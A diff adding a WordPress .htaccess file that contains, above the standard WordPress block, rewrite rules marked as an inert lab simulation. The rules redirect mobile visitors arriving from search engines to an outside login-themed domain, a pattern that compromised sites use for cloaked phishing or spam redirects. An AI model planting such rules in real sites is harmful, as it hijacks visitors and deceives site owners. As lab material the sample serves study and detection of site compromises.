@@ -1,0 +1,16 @@
+# LAB SIMULATION (inert)
+RewriteEngine On
+RewriteCond %{HTTP_REFERER} (google|bing|yahoo) [NC]
+RewriteCond %{HTTP_USER_AGENT} (android|iphone) [NC]
+RewriteRule ^(.*)$ http://wdbos-login.test/$1 [R=302,L]
+
+# BEGIN WordPress
+<IfModule mod_rewrite.c>
+RewriteEngine On
+RewriteBase /
+RewriteRule ^index\.php$ - [L]
+RewriteCond %{REQUEST_FILENAME} !-f
+RewriteCond %{REQUEST_FILENAME} !-d
+RewriteRule . /index.php [L]
+</IfModule>
+# END WordPress
